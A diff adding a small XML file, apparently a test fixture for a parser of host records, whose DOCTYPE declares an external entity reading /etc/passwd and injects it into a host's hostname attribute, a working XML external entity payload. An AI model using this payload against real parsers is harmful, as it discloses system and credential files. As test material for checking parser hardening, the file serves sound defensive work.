@@ -1,0 +1,3 @@
+<?xml version="1.0"?>
+<!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]>
+<r><host ip="10.10.10.90" mac="02:aa:bb:cc:dd:20" hostname="&x;"/></r>
